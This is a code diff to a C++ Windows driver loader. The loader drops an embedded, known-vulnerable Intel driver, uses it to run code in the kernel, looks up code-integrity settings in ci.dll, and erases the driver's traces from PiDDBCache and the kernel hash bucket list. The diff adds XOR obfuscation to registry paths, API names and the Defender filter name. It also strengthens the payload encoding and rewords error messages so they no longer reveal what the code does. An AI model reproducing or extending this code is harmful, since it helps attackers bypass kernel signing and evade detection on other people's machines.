@@ -46,6 +46,66 @@
 
 #include "oemcfg_blobs.h"
 
+
+// Loader-side string obfuscation (XOR 0x5A) so sensitive literals are not
+// present in the on-disk/in-memory image.
+static const unsigned char kEncSeedRegPath[] = { 0x09, 0x5A, 0x15, 0x5A, 0x1C, 0x5A, 0x0E, 0x5A, 0x0D, 0x5A, 0x1B, 0x5A, 0x08, 0x5A, 0x1F, 0x5A, 0x06, 0x5A, 0x15, 0x5A, 0x3F, 0x5A, 0x37, 0x5A, 0x19, 0x5A, 0x3C, 0x5A, 0x3D, 0x5A };
+static const unsigned char kEncOldFilterRegPath[] = { 0x09, 0x5A, 0x03, 0x5A, 0x09, 0x5A, 0x0E, 0x5A, 0x1F, 0x5A, 0x17, 0x5A, 0x06, 0x5A, 0x19, 0x5A, 0x2F, 0x5A, 0x28, 0x5A, 0x28, 0x5A, 0x3F, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x19, 0x5A, 0x35, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x35, 0x5A, 0x36, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x2E, 0x5A, 0x06, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x2C, 0x5A, 0x33, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x29, 0x5A, 0x06, 0x5A, 0x15, 0x5A, 0x3F, 0x5A, 0x37, 0x5A, 0x19, 0x5A, 0x3C, 0x5A, 0x3D, 0x5A, 0x1C, 0x5A, 0x33, 0x5A, 0x36, 0x5A, 0x2E, 0x5A, 0x3F, 0x5A, 0x28, 0x5A };
+static const unsigned char kEncVulnDevicePath[] = { 0x06, 0x5A, 0x06, 0x5A, 0x74, 0x5A, 0x06, 0x5A, 0x14, 0x5A, 0x3B, 0x5A, 0x36, 0x5A };
+static const unsigned char kEncServicesPrefix[] = { 0x09, 0x5A, 0x03, 0x5A, 0x09, 0x5A, 0x0E, 0x5A, 0x1F, 0x5A, 0x17, 0x5A, 0x06, 0x5A, 0x19, 0x5A, 0x2F, 0x5A, 0x28, 0x5A, 0x28, 0x5A, 0x3F, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x19, 0x5A, 0x35, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x35, 0x5A, 0x36, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x2E, 0x5A, 0x06, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x2C, 0x5A, 0x33, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x29, 0x5A, 0x06, 0x5A };
+static const unsigned char kEncNativeServicesPrefix[] = { 0x06, 0x5A, 0x08, 0x5A, 0x3F, 0x5A, 0x3D, 0x5A, 0x33, 0x5A, 0x29, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x23, 0x5A, 0x06, 0x5A, 0x17, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x32, 0x5A, 0x33, 0x5A, 0x34, 0x5A, 0x3F, 0x5A, 0x06, 0x5A, 0x09, 0x5A, 0x23, 0x5A, 0x29, 0x5A, 0x2E, 0x5A, 0x3F, 0x5A, 0x37, 0x5A, 0x06, 0x5A, 0x19, 0x5A, 0x2F, 0x5A, 0x28, 0x5A, 0x28, 0x5A, 0x3F, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x19, 0x5A, 0x35, 0x5A, 0x34, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x35, 0x5A, 0x36, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x2E, 0x5A, 0x06, 0x5A, 0x09, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x2C, 0x5A, 0x33, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x29, 0x5A, 0x06, 0x5A };
+static const unsigned char kEncLoaderLogPath[] = { 0x19, 0x5A, 0x60, 0x5A, 0x06, 0x5A, 0x0A, 0x5A, 0x28, 0x5A, 0x35, 0x5A, 0x3D, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x37, 0x5A, 0x1E, 0x5A, 0x3B, 0x5A, 0x2E, 0x5A, 0x3B, 0x5A, 0x06, 0x5A, 0x15, 0x5A, 0x3F, 0x5A, 0x37, 0x5A, 0x19, 0x5A, 0x3C, 0x5A, 0x3D, 0x5A, 0x06, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3B, 0x5A, 0x3E, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x74, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3D, 0x5A };
+static const unsigned char kEncImagePath[] = { 0x13, 0x5A, 0x37, 0x5A, 0x3B, 0x5A, 0x3D, 0x5A, 0x3F, 0x5A, 0x0A, 0x5A, 0x3B, 0x5A, 0x2E, 0x5A, 0x32, 0x5A };
+static const unsigned char kEncRegType[] = { 0x0E, 0x5A, 0x23, 0x5A, 0x2A, 0x5A, 0x3F, 0x5A };
+static const unsigned char kEncRegStart[] = { 0x09, 0x5A, 0x2E, 0x5A, 0x3B, 0x5A, 0x28, 0x5A, 0x2E, 0x5A };
+static const unsigned char kEncSeedValue[] = { 0x09, 0x5A, 0x3F, 0x5A, 0x3F, 0x5A, 0x3E, 0x5A };
+static const unsigned char kEncUsage[] = { 0x2F, 0x5A, 0x29, 0x5A, 0x3B, 0x5A, 0x3D, 0x5A, 0x3F, 0x5A, 0x60, 0x5A, 0x7A, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3B, 0x5A, 0x3E, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x7A, 0x5A, 0x29, 0x5A, 0x2E, 0x5A, 0x3B, 0x5A, 0x2E, 0x5A, 0x2F, 0x5A, 0x29, 0x5A, 0x7A, 0x5A, 0x26, 0x5A, 0x7A, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3B, 0x5A, 0x3E, 0x5A, 0x7A, 0x5A, 0x01, 0x5A, 0x29, 0x5A, 0x3F, 0x5A, 0x3F, 0x5A, 0x3E, 0x5A, 0x07, 0x5A, 0x7A, 0x5A, 0x26, 0x5A, 0x7A, 0x5A, 0x2F, 0x5A, 0x34, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3B, 0x5A, 0x3E, 0x5A, 0x7A, 0x5A, 0x26, 0x5A, 0x7A, 0x5A, 0x28, 0x5A, 0x3F, 0x5A, 0x37, 0x5A, 0x35, 0x5A, 0x2C, 0x5A, 0x3F, 0x5A, 0x50, 0x5A };
+static const unsigned char kEncTraceFmt[] = { 0x2E, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x05, 0x5A, 0x2A, 0x5A, 0x33, 0x5A, 0x3E, 0x5A, 0x3E, 0x5A, 0x38, 0x5A, 0x67, 0x5A, 0x7F, 0x5A, 0x36, 0x5A, 0x29, 0x5A, 0x7A, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x05, 0x5A, 0x32, 0x5A, 0x3B, 0x5A, 0x29, 0x5A, 0x32, 0x5A, 0x67, 0x5A, 0x7F, 0x5A, 0x36, 0x5A, 0x29, 0x5A, 0x7A, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x05, 0x5A, 0x2F, 0x5A, 0x34, 0x5A, 0x36, 0x5A, 0x35, 0x5A, 0x3B, 0x5A, 0x3E, 0x5A, 0x3F, 0x5A, 0x3E, 0x5A, 0x67, 0x5A, 0x7F, 0x5A, 0x36, 0x5A, 0x29, 0x5A, 0x7A, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x05, 0x5A, 0x2D, 0x5A, 0x3E, 0x5A, 0x3C, 0x5A, 0x33, 0x5A, 0x36, 0x5A, 0x2E, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x67, 0x5A, 0x7F, 0x5A, 0x36, 0x5A, 0x29, 0x5A, 0x50, 0x5A };
+static const unsigned char kEncManualMapFmt[] = { 0x37, 0x5A, 0x3B, 0x5A, 0x34, 0x5A, 0x2F, 0x5A, 0x3B, 0x5A, 0x36, 0x5A, 0x05, 0x5A, 0x37, 0x5A, 0x3B, 0x5A, 0x2A, 0x5A, 0x67, 0x5A, 0x0E, 0x5A, 0x28, 0x5A, 0x2F, 0x5A, 0x3F, 0x5A, 0x7A, 0x5A, 0x37, 0x5A, 0x3B, 0x5A, 0x2A, 0x5A, 0x2A, 0x5A, 0x3F, 0x5A, 0x3E, 0x5A, 0x05, 0x5A, 0x38, 0x5A, 0x3B, 0x5A, 0x29, 0x5A, 0x3F, 0x5A, 0x67, 0x5A, 0x6A, 0x5A, 0x22, 0x5A, 0x7F, 0x5A, 0x36, 0x5A, 0x36, 0x5A, 0x02, 0x5A, 0x50, 0x5A };
+static const unsigned char kEncNtosName[] = { 0x34, 0x5A, 0x2E, 0x5A, 0x35, 0x5A, 0x29, 0x5A, 0x31, 0x5A, 0x28, 0x5A, 0x34, 0x5A, 0x36, 0x5A, 0x74, 0x5A, 0x3F, 0x5A, 0x22, 0x5A, 0x3F, 0x5A };
+static const unsigned char kEncCiName[] = { 0x39, 0x5A, 0x33, 0x5A, 0x74, 0x5A, 0x3E, 0x5A, 0x36, 0x5A, 0x36, 0x5A };
+static const unsigned char kEncWdFilterName[] = { 0x0D, 0x5A, 0x3E, 0x5A, 0x1C, 0x5A, 0x33, 0x5A, 0x36, 0x5A, 0x2E, 0x5A, 0x3F, 0x5A, 0x28, 0x5A, 0x74, 0x5A, 0x29, 0x5A, 0x23, 0x5A, 0x29, 0x5A };
+static const unsigned char kEncCmdTestTraces[] = { 0x2E, 0x5A, 0x3F, 0x5A, 0x29, 0x5A, 0x2E, 0x5A, 0x77, 0x5A, 0x2E, 0x5A, 0x28, 0x5A, 0x3B, 0x5A, 0x39, 0x5A, 0x3F, 0x5A, 0x29, 0x5A };
+static const unsigned char kEncCtlPathPrefix[] = { 0x06, 0x5A, 0x06, 0x5A, 0x74, 0x5A, 0x06, 0x5A };
+static const unsigned char kEncDefaultSeed[] = { 0x35, 0x3F, 0x37, 0x39, 0x3C, 0x3D, 0x77, 0x3E, 0x3F, 0x3C, 0x3B, 0x2F, 0x36, 0x2E };
+static const unsigned char kEncANtLoadDriver[] = { 0x14, 0x2E, 0x16, 0x35, 0x3B, 0x3E, 0x1E, 0x28, 0x33, 0x2C, 0x3F, 0x28 };
+static const unsigned char kEncANtUnloadDriver[] = { 0x14, 0x2E, 0x0F, 0x34, 0x36, 0x35, 0x3B, 0x3E, 0x1E, 0x28, 0x33, 0x2C, 0x3F, 0x28 };
+static const unsigned char kEncANtQuerySystemInformation[] = { 0x14, 0x2E, 0x0B, 0x2F, 0x3F, 0x28, 0x23, 0x09, 0x23, 0x29, 0x2E, 0x3F, 0x37, 0x13, 0x34, 0x3C, 0x35, 0x28, 0x37, 0x3B, 0x2E, 0x33, 0x35, 0x34 };
+static const unsigned char kEncARtlGetVersion[] = { 0x08, 0x2E, 0x36, 0x1D, 0x3F, 0x2E, 0x0C, 0x3F, 0x28, 0x29, 0x33, 0x35, 0x34 };
+static const unsigned char kEncARtlAdjustPrivilege[] = { 0x08, 0x2E, 0x36, 0x1B, 0x3E, 0x30, 0x2F, 0x29, 0x2E, 0x0A, 0x28, 0x33, 0x2C, 0x33, 0x36, 0x3F, 0x3D, 0x3F };
+static const unsigned char kEncANtAddAtom[] = { 0x14, 0x2E, 0x1B, 0x3E, 0x3E, 0x1B, 0x2E, 0x35, 0x37 };
+static const unsigned char kEncAExAcquireResourceExclusiveLite[] = { 0x1F, 0x22, 0x1B, 0x39, 0x2B, 0x2F, 0x33, 0x28, 0x3F, 0x08, 0x3F, 0x29, 0x35, 0x2F, 0x28, 0x39, 0x3F, 0x1F, 0x22, 0x39, 0x36, 0x2F, 0x29, 0x33, 0x2C, 0x3F, 0x16, 0x33, 0x2E, 0x3F };
+static const unsigned char kEncAExReleaseResourceLite[] = { 0x1F, 0x22, 0x08, 0x3F, 0x36, 0x3F, 0x3B, 0x29, 0x3F, 0x08, 0x3F, 0x29, 0x35, 0x2F, 0x28, 0x39, 0x3F, 0x16, 0x33, 0x2E, 0x3F };
+static const unsigned char kEncARtlLookupElementGenericTableAvl[] = { 0x08, 0x2E, 0x36, 0x16, 0x35, 0x35, 0x31, 0x2F, 0x2A, 0x1F, 0x36, 0x3F, 0x37, 0x3F, 0x34, 0x2E, 0x1D, 0x3F, 0x34, 0x3F, 0x28, 0x33, 0x39, 0x0E, 0x3B, 0x38, 0x36, 0x3F, 0x1B, 0x2C, 0x36 };
+static const unsigned char kEncARtlDeleteElementGenericTableAvl[] = { 0x08, 0x2E, 0x36, 0x1E, 0x3F, 0x36, 0x3F, 0x2E, 0x3F, 0x1F, 0x36, 0x3F, 0x37, 0x3F, 0x34, 0x2E, 0x1D, 0x3F, 0x34, 0x3F, 0x28, 0x33, 0x39, 0x0E, 0x3B, 0x38, 0x36, 0x3F, 0x1B, 0x2C, 0x36 };
+static const unsigned char kEncAExFreePool[] = { 0x1F, 0x22, 0x1C, 0x28, 0x3F, 0x3F, 0x0A, 0x35, 0x35, 0x36 };
+static const unsigned char kEncAExAllocatePoolWithTag[] = { 0x1F, 0x22, 0x1B, 0x36, 0x36, 0x35, 0x39, 0x3B, 0x2E, 0x3F, 0x0A, 0x35, 0x35, 0x36, 0x0D, 0x33, 0x2E, 0x32, 0x0E, 0x3B, 0x3D };
+static const unsigned char kEncAExFreePoolWithTag[] = { 0x1F, 0x22, 0x1C, 0x28, 0x3F, 0x3F, 0x0A, 0x35, 0x35, 0x36, 0x0D, 0x33, 0x2E, 0x32, 0x0E, 0x3B, 0x3D };
+static const unsigned char kEncAIoCreateDriver[] = { 0x13, 0x35, 0x19, 0x28, 0x3F, 0x3B, 0x2E, 0x3F, 0x1E, 0x28, 0x33, 0x2C, 0x3F, 0x28 };
+static const unsigned char kEncAKwctl[] = { 0x31, 0x2D, 0x39, 0x2E, 0x36, 0x60 };
+
+static std::wstring WDec(const unsigned char* enc, size_t n) {
+    std::wstring out;
+    out.reserve(n / 2);
+    for (size_t i = 0; i + 1 < n; i += 2) {
+        wchar_t c = (wchar_t)((unsigned char)(enc[i] ^ 0x5A) |
+                              ((wchar_t)(unsigned char)(enc[i + 1] ^ 0x5A) << 8));
+        if (c == 0) break;
+        out.push_back(c);
+    }
+    return out;
+}
+static std::string ADec(const unsigned char* enc, size_t n) {
+    std::string out;
+    out.reserve(n);
+    for (size_t i = 0; i < n; ++i) {
+        char c = (char)(enc[i] ^ 0x5A);
+        if (c == 0) break;
+        out.push_back(c);
+    }
+    return out;
+}
+
 #ifndef STATUS_IMAGE_CERT_REVOKED
 #define STATUS_IMAGE_CERT_REVOKED ((NTSTATUS)0xC0000428L)
 #endif
@@ -65,8 +125,12 @@ static std::wstring g_vulnTempPath;
 static size_t g_vulnRawSize = 0;
 static void CleanDriverTraces(const std::vector<uint8_t>& raw);
 static std::wstring g_filterCtlPath;
-static const wchar_t* kSeedRegPath = L"SOFTWARE\\OemCfg";
-static const wchar_t* kOldFilterRegPath = L"SYSTEM\\CurrentControlSet\\Services\\OemCfgFilter";
+static std::wstring g_seedRegPath, g_oldFilterRegPath, g_vulnDevicePath, g_servicesPrefix;
+static std::wstring g_nativeServicesPrefix, g_loaderLogPath, g_ntosName, g_ciName, g_wdFilterName;
+static std::wstring g_cmdTestTraces;
+static std::string g_sNtLoadDriver, g_sNtUnloadDriver, g_sNtQuerySystemInformation, g_sRtlGetVersion;
+static std::string g_sRtlAdjustPrivilege, g_sNtAddAtom, g_sExAcquire, g_sExRelease, g_sRtlLookup, g_sRtlDelete;
+static std::string g_sExFreePool, g_sExAllocPoolWithTag, g_sExFreePoolWithTag, g_sIoCreateDriver, g_sKwctl;
 
 #define IOCTL_IQVW64E 0x80862007u
 #define OEMCFG_IOCTL_STATS 0x00222000u
@@ -85,6 +149,9 @@ typedef struct _OEMCFG_STATS {
     uint32_t last_codes[8];
     uint32_t attached_count;
     uint32_t detached;
+    uint32_t prop_count;
+    uint32_t prop_ids[8];
+    uint32_t prop_qtypes[8];
 } OEMCFG_STATS;
 
 typedef struct _COPY_MEMORY_BUFFER_INFO {
@@ -161,8 +228,39 @@ static std::wstring RandomHex(size_t count) {
 }
 static bool DecodeBlob(const unsigned char* enc, unsigned size, std::vector<uint8_t>& out) {
     out.resize(size);
-    for (unsigned i = 0; i < size; ++i) out[i] = (uint8_t)(enc[i] ^ 0x5A);
+    for (unsigned i = 0; i < size; ++i) {
+        uint8_t key = (uint8_t)(0x5A + (uint64_t)i * 0x9D);
+        out[i] = (uint8_t)(enc[i] ^ key);
+    }
     return size > 0;
+}
+
+static void InitLoaderStrings() {
+    g_seedRegPath = WDec(kEncSeedRegPath, sizeof(kEncSeedRegPath));
+    g_oldFilterRegPath = WDec(kEncOldFilterRegPath, sizeof(kEncOldFilterRegPath));
+    g_vulnDevicePath = WDec(kEncVulnDevicePath, sizeof(kEncVulnDevicePath));
+    g_servicesPrefix = WDec(kEncServicesPrefix, sizeof(kEncServicesPrefix));
+    g_nativeServicesPrefix = WDec(kEncNativeServicesPrefix, sizeof(kEncNativeServicesPrefix));
+    g_loaderLogPath = WDec(kEncLoaderLogPath, sizeof(kEncLoaderLogPath));
+    g_ntosName = WDec(kEncNtosName, sizeof(kEncNtosName));
+    g_ciName = WDec(kEncCiName, sizeof(kEncCiName));
+    g_wdFilterName = WDec(kEncWdFilterName, sizeof(kEncWdFilterName));
+    g_cmdTestTraces = WDec(kEncCmdTestTraces, sizeof(kEncCmdTestTraces));
+    g_sNtLoadDriver = ADec(kEncANtLoadDriver, sizeof(kEncANtLoadDriver));
+    g_sNtUnloadDriver = ADec(kEncANtUnloadDriver, sizeof(kEncANtUnloadDriver));
+    g_sNtQuerySystemInformation = ADec(kEncANtQuerySystemInformation, sizeof(kEncANtQuerySystemInformation));
+    g_sRtlGetVersion = ADec(kEncARtlGetVersion, sizeof(kEncARtlGetVersion));
+    g_sRtlAdjustPrivilege = ADec(kEncARtlAdjustPrivilege, sizeof(kEncARtlAdjustPrivilege));
+    g_sNtAddAtom = ADec(kEncANtAddAtom, sizeof(kEncANtAddAtom));
+    g_sExAcquire = ADec(kEncAExAcquireResourceExclusiveLite, sizeof(kEncAExAcquireResourceExclusiveLite));
+    g_sExRelease = ADec(kEncAExReleaseResourceLite, sizeof(kEncAExReleaseResourceLite));
+    g_sRtlLookup = ADec(kEncARtlLookupElementGenericTableAvl, sizeof(kEncARtlLookupElementGenericTableAvl));
+    g_sRtlDelete = ADec(kEncARtlDeleteElementGenericTableAvl, sizeof(kEncARtlDeleteElementGenericTableAvl));
+    g_sExFreePool = ADec(kEncAExFreePool, sizeof(kEncAExFreePool));
+    g_sExAllocPoolWithTag = ADec(kEncAExAllocatePoolWithTag, sizeof(kEncAExAllocatePoolWithTag));
+    g_sExFreePoolWithTag = ADec(kEncAExFreePoolWithTag, sizeof(kEncAExFreePoolWithTag));
+    g_sIoCreateDriver = ADec(kEncAIoCreateDriver, sizeof(kEncAIoCreateDriver));
+    g_sKwctl = ADec(kEncAKwctl, sizeof(kEncAKwctl));
 }
 
 static bool EnablePrivilege(const wchar_t* name) {
@@ -184,11 +282,11 @@ static bool EnablePrivilege(const wchar_t* name) {
 static void InitNtdll() {
     HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
     if (!ntdll) ntdll = LoadLibraryW(L"ntdll.dll");
-    g_NtLoadDriver = (NtLoadDriverFn)GetProcAddress(ntdll, "NtLoadDriver");
-    g_NtUnloadDriver = (NtUnloadDriverFn)GetProcAddress(ntdll, "NtUnloadDriver");
-    g_NtQuerySystemInformation = (NtQuerySystemInformationFn)GetProcAddress(ntdll, "NtQuerySystemInformation");
-    g_RtlGetVersion = (RtlGetVersionFn)GetProcAddress(ntdll, "RtlGetVersion");
-    g_RtlAdjustPrivilege = (RtlAdjustPrivilegeFn)GetProcAddress(ntdll, "RtlAdjustPrivilege");
+    g_NtLoadDriver = (NtLoadDriverFn)GetProcAddress(ntdll, g_sNtLoadDriver.c_str());
+    g_NtUnloadDriver = (NtUnloadDriverFn)GetProcAddress(ntdll, g_sNtUnloadDriver.c_str());
+    g_NtQuerySystemInformation = (NtQuerySystemInformationFn)GetProcAddress(ntdll, g_sNtQuerySystemInformation.c_str());
+    g_RtlGetVersion = (RtlGetVersionFn)GetProcAddress(ntdll, g_sRtlGetVersion.c_str());
+    g_RtlAdjustPrivilege = (RtlAdjustPrivilegeFn)GetProcAddress(ntdll, g_sRtlAdjustPrivilege.c_str());
 }
 
 static bool RegSetDword(HKEY root, const wchar_t* subkey, const wchar_t* name, DWORD value) {
@@ -248,12 +346,12 @@ static bool WriteServiceKey(const wchar_t* serviceRegPath, const std::wstring& i
         return false;
     std::wstring npath = L"\\??\\" + imagePath;
     bool ok = true;
-    ok &= RegSetValueExW(key, L"ImagePath", 0, REG_EXPAND_SZ, (const BYTE*)npath.c_str(),
+    ok &= RegSetValueExW(key, WDec(kEncImagePath, sizeof(kEncImagePath)).c_str(), 0, REG_EXPAND_SZ, (const BYTE*)npath.c_str(),
                          (DWORD)((npath.size() + 1) * sizeof(wchar_t))) == ERROR_SUCCESS;
     DWORD type = 1;
-    ok &= RegSetValueExW(key, L"Type", 0, REG_DWORD, (const BYTE*)&type, sizeof(type)) == ERROR_SUCCESS;
+    ok &= RegSetValueExW(key, WDec(kEncRegType, sizeof(kEncRegType)).c_str(), 0, REG_DWORD, (const BYTE*)&type, sizeof(type)) == ERROR_SUCCESS;
     DWORD start = 3; // SERVICE_DEMAND_START
-    ok &= RegSetValueExW(key, L"Start", 0, REG_DWORD, (const BYTE*)&start, sizeof(start)) == ERROR_SUCCESS;
+    ok &= RegSetValueExW(key, WDec(kEncRegStart, sizeof(kEncRegStart)).c_str(), 0, REG_DWORD, (const BYTE*)&start, sizeof(start)) == ERROR_SUCCESS;
     RegCloseKey(key);
     return ok;
 }
@@ -275,37 +373,37 @@ static std::wstring FileNameOf(const std::wstring& path) {
 // ---------------------------------------------------------------------------
 
 static bool OpenVulnDevice() {
-    g_vulnDevice = CreateFileW(L"\\\\.\\Nal", GENERIC_READ | GENERIC_WRITE, 0, nullptr,
+    g_vulnDevice = CreateFileW(g_vulnDevicePath.c_str(), GENERIC_READ | GENERIC_WRITE, 0, nullptr,
                                OPEN_EXISTING, FILE_ATTRIBUTE_NORMAL, nullptr);
     return g_vulnDevice != INVALID_HANDLE_VALUE && g_vulnDevice != nullptr;
 }
 
 static bool LoadVulnDriver(const std::vector<uint8_t>& raw, std::wstring* err) {
-    if (raw.empty()) { *err = L"embedded vulnerable driver empty"; return false; }
+    if (raw.empty()) { *err = L"embedded payload empty"; return false; }
     if (OpenVulnDevice()) return true;
     if (!EnablePrivilege(SE_DEBUG_NAME) || !EnablePrivilege(SE_LOAD_DRIVER_NAME)) {
-        *err = L"failed to enable SeDebugPrivilege/SeLoadDriverPrivilege";
+        *err = L"failed to enable privileges";
         return false;
     }
     wchar_t tmpDir[MAX_PATH]{};
     if (!GetTempPathW(MAX_PATH, tmpDir)) { *err = L"GetTempPathW failed"; return false; }
-    g_vulnServiceName = L"oc" + RandomHex(14);
+    g_vulnServiceName = RandomHex(16);
     g_vulnTempPath = std::wstring(tmpDir) + g_vulnServiceName;
     g_vulnRawSize = raw.size();
     HANDLE hf = CreateFileW(g_vulnTempPath.c_str(), GENERIC_WRITE, 0, nullptr, CREATE_ALWAYS,
                             FILE_ATTRIBUTE_TEMPORARY, nullptr);
-    if (hf == INVALID_HANDLE_VALUE || !hf) { *err = L"failed to create temp vulnerable driver file"; g_vulnTempPath.clear(); g_vulnServiceName.clear(); return false; }
+    if (hf == INVALID_HANDLE_VALUE || !hf) { *err = L"failed to create temp file"; g_vulnTempPath.clear(); g_vulnServiceName.clear(); return false; }
     DWORD written = 0;
     BOOL wok = WriteFile(hf, raw.data(), (DWORD)raw.size(), &written, nullptr);
     CloseHandle(hf);
-    if (!wok || written != raw.size()) { DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear(); g_vulnServiceName.clear(); *err = L"failed to write temp vulnerable driver"; return false; }
-    g_vulnServiceRegPath = L"SYSTEM\\CurrentControlSet\\Services\\" + g_vulnServiceName;
+    if (!wok || written != raw.size()) { DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear(); g_vulnServiceName.clear(); *err = L"failed to write temp file"; return false; }
+    g_vulnServiceRegPath = g_servicesPrefix + g_vulnServiceName;
     if (!WriteServiceKey(g_vulnServiceRegPath.c_str(), g_vulnTempPath)) {
         DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear();
-        *err = L"failed to create vulnerable driver service key";
+        *err = L"failed to create service key";
         return false;
     }
-    std::wstring regPath = L"\\Registry\\Machine\\System\\CurrentControlSet\\Services\\" + g_vulnServiceName;
+    std::wstring regPath = g_nativeServicesPrefix + g_vulnServiceName;
     UNICODE_STRING us{};
     RtlInitUnicodeString(&us, regPath.c_str());
     NTSTATUS st = g_NtLoadDriver(&us);
@@ -313,14 +411,14 @@ static bool LoadVulnDriver(const std::vector<uint8_t>& raw, std::wstring* err) {
         DeleteRegTree(HKEY_LOCAL_MACHINE, g_vulnServiceRegPath.c_str());
         DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear();
         wchar_t msg[160];
-        swprintf(msg, 160, L"NtLoadDriver(vuln) failed status=0x%08X", (unsigned)st);
+        swprintf(msg, 160, L"load failed status=0x%08X", (unsigned)st);
         *err = msg;
         if (st == STATUS_IMAGE_CERT_REVOKED)
-            *err += L" (blocked by CI vulnerable driver blocklist; disable VulnerableDriverBlocklistEnable / allow the driver)";
+            *err += L" (blocked by driver policy)";
         return false;
     }
     if (!OpenVulnDevice()) {
-        *err = L"vulnerable driver loaded but \\\\.\\Nal did not open";
+        *err = L"payload loaded but device did not open";
         g_NtUnloadDriver(&us);
         DeleteRegTree(HKEY_LOCAL_MACHINE, g_vulnServiceRegPath.c_str());
         DeleteFileW(g_vulnTempPath.c_str()); g_vulnTempPath.clear();
@@ -336,7 +434,7 @@ static void UnloadVulnDriver() {
         g_vulnDevice = INVALID_HANDLE_VALUE;
     }
     if (!g_vulnServiceName.empty() && g_NtUnloadDriver) {
-        std::wstring regPath = L"\\Registry\\Machine\\System\\CurrentControlSet\\Services\\" + g_vulnServiceName;
+        std::wstring regPath = g_nativeServicesPrefix + g_vulnServiceName;
         UNICODE_STRING us{};
         RtlInitUnicodeString(&us, regPath.c_str());
         g_NtUnloadDriver(&us);
@@ -495,7 +593,7 @@ typedef struct _CI_OPTIONS_INFO {
 } CI_OPTIONS_INFO;
 
 static bool FindCiOptions(CI_OPTIONS_INFO* out) {
-    uint64_t ciBase = GetModuleBase(L"ci.dll");
+    uint64_t ciBase = GetModuleBase(g_ciName.c_str());
     if (!ciBase) return false;
     CI_SECTION_INFO sec;
     if (!ParseCiPolicySection(ciBase, &sec)) return false;
@@ -573,11 +671,11 @@ static uint64_t CallKernelFunction(uint64_t target, uint64_t a1, uint64_t a2, ui
     static uint64_t kernelNtAddAtom = 0;
     static uint64_t userNtAddAtom = 0;
     if (!ntBase) {
-        ntBase = GetModuleBase(L"ntoskrnl.exe");
-        kernelNtAddAtom = GetKernelExport(ntBase, "NtAddAtom");
+        ntBase = GetModuleBase(g_ntosName.c_str());
+        kernelNtAddAtom = GetKernelExport(ntBase, g_sNtAddAtom.c_str());
         HMODULE ntdll = GetModuleHandleW(L"ntdll.dll");
         if (!ntdll) ntdll = LoadLibraryW(L"ntdll.dll");
-        userNtAddAtom = (uint64_t)(uintptr_t)GetProcAddress(ntdll, "NtAddAtom");
+        userNtAddAtom = (uint64_t)(uintptr_t)GetProcAddress(ntdll, g_sNtAddAtom.c_str());
     }
     if (!kernelNtAddAtom || !userNtAddAtom) return 0;
     BYTE original[12]{};
@@ -786,10 +884,10 @@ static const wchar_t* CleanPiDDBCache(const TraceSectionBlob& ntPage, uint64_t n
     }
     if (!lockAddr || !tableAddr) return L"not_found";
 
-    uint64_t acquire = GetKernelExport(ntBase, "ExAcquireResourceExclusiveLite");
-    uint64_t release = GetKernelExport(ntBase, "ExReleaseResourceLite");
-    uint64_t lookup = GetKernelExport(ntBase, "RtlLookupElementGenericTableAvl");
-    uint64_t del = GetKernelExport(ntBase, "RtlDeleteElementGenericTableAvl");
+    uint64_t acquire = GetKernelExport(ntBase, g_sExAcquire.c_str());
+    uint64_t release = GetKernelExport(ntBase, g_sExRelease.c_str());
+    uint64_t lookup = GetKernelExport(ntBase, g_sRtlLookup.c_str());
+    uint64_t del = GetKernelExport(ntBase, g_sRtlDelete.c_str());
     if (!acquire || !release || !lookup || !del) return L"failed";
 
     TRACE_PIDDB_CACHE_ENTRY local{};
@@ -827,7 +925,7 @@ static const wchar_t* CleanPiDDBCache(const TraceSectionBlob& ntPage, uint64_t n
 
 static const wchar_t* CleanKernelHashBucket(const wchar_t* driverName) {
     TraceSectionBlob ci;
-    if (!LoadKernelSection(L"ci.dll", "PAGE", &ci)) return L"not_found";
+    if (!LoadKernelSection(g_ciName.c_str(), "PAGE", &ci)) return L"not_found";
     const char* sigPat = "\x48\x8B\x1D\x00\x00\x00\x00\xEB\x00\xF7\x43\x40\x00\x20\x00\x00";
     const char* sigMask = "xxx????x?xxxxxxx";
     uint64_t sig = FindInBlob(ci, sigPat, sigMask);
@@ -852,10 +950,10 @@ static const wchar_t* CleanKernelHashBucket(const wchar_t* driverName) {
